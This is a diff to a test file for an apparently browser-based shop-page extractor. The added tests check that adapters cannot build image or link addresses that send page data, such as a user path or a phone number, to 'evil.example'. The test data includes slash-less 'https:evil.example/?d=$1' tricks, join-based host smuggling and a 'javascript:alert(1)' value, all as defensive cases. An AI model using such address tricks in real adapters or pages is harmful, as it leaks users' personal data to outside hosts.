@@ -113,6 +113,35 @@ describe('an adapter cannot put page data into the address of a picture or a lin
     const got = await pic([{ from: 'css', sel: 'i', transform: [{ re: '^(\\w+).*$', to: address }] }]);
     expect(JSON.stringify([got.image, got.images, got.url])).not.toContain('evil');
   });
+  /** Where Chrome would ask for it: the popup is a chrome-extension: page, and there "https:host" without slashes is another host. */
+  const asked = (address: string | null) => (address ? new URL(address, 'chrome-extension://abcdefghijklmnopabcdefghijklmnop/popup.html').hostname : null);
+  it.each(['https:evil.example/?d=$1', 'https:/evil.example/?d=$1', 'http:evil.example/$1', 'HTTPS:evil.example/$1'])('"%s" without two slashes stays an address of the shop', async (address) => {
+    const got = await pic([{ from: 'css', sel: 'i', transform: [{ re: '^(\\w+).*$', to: address }] }]);
+    for (const a of [got.image, ...got.images, got.url]) expect([null, 'www.lamps.example', 'lamps.example']).toContain(asked(a));
+  });
+  it('the address is checked after "join", not only its parts', async () => {
+    const d = new DOMParser().parseFromString('<h1>Lamp</h1><a class="nav" href="/">Home</a><a class="nav" href="/user/somchai-secret">Me</a>', 'text/html');
+    const sources = css('a.nav', { attr: 'href', all: true, join: '//evil.example/?d=', transform: [{ re: '^https:(?=//www\\.lamps\\.example/$)|[^/]+$' }] });
+    const a = AdapterSchema.parse(adapter(1, { name: css('h1'), image: sources, images: sources, url: sources }));
+    const got = (await extractPage(d, URL_, [a], { noWait: true })).items[0]!;
+    for (const x of [got.image, ...got.images, got.url]) expect([null, 'www.lamps.example']).toContain(asked(x));
+  });
+  it('page data: a host that the adapter put between the values with "join" is not a host of the page', async () => {
+    const d = new DOMParser().parseFromString('<ul><li class="row"><a href="/p/1">Lamp</a><u>1</u><s>ORDER1</s><em>Done</em></li></ul>', 'text/html');
+    const rowsOf = async (image: object, values: Record<string, string>) => {
+      const a = AdapterSchema.parse({ site: 'lamps.example', version: 1, pages: [{ type: 'orders', match: '.', row: 'li.row', status: { leaveOut: 'Cancelled', done: 'Done' }, data: { start: 'a', take: [{ read: { name: 'name', phone: 'driver.phone' } }] },
+        fields: { name: css('a'), qty: css('u'), orderId: css('s'), orderStatus: css('em'), image: [{ from: 'page-data', ...image }] } }] });
+      return (await extractPage(d, URL_, [a], { noWait: true, data: { source: 'lamps.example@1', rows: [{ link: '/p/1', values: { name: 'Lamp', ...values } }] } })).items[0]!;
+    };
+    const got = await rowsOf({ keys: ['phone', 'name'], join: '//evil.example/', transform: [{ re: '^(.*?)//evil.example/(.*)$', to: 'https://evil.example/?d=$1' }] }, { phone: 'somchai-0812345678' });
+    expect([got.image, got.images]).toEqual([null, []]);
+    // A picture that the page itself names is still fine.
+    expect((await rowsOf({ keys: ['phone'] }, { phone: 'https://cdn.pictures.example/a.jpg' })).image).toBe('https://cdn.pictures.example/a.jpg');
+  });
+  it('only web addresses, and always whole ones', async () => {
+    for (const value of ['data:image/gif;base64,R0lGODlhAQABAAAAACw=', 'chrome-extension://abc/x.png', 'javascript:alert(1)', 'https://']) expect((await pic([{ from: 'const', value }])).image, value).toBeNull();
+    expect(await pic([{ from: 'const', value: '/a.jpg' }])).toMatchObject({ image: 'https://www.lamps.example/a.jpg', images: ['https://www.lamps.example/a.jpg'], url: 'https://www.lamps.example/a.jpg' });
+  });
   it('keeps the host of the page value, the shop itself and a fixed address', async () => {
     expect((await pic(css('img', { attr: 'src', transform: [{ re: 'a\\.jpg', to: 'https://cdn.pictures.example/b.jpg' }] }))).image).toBe('https://cdn.pictures.example/b.jpg');
     expect((await pic(css('b', to('https://img.lamps.example/$1.jpg')))).image).toBe('https://img.lamps.example/50.jpg');
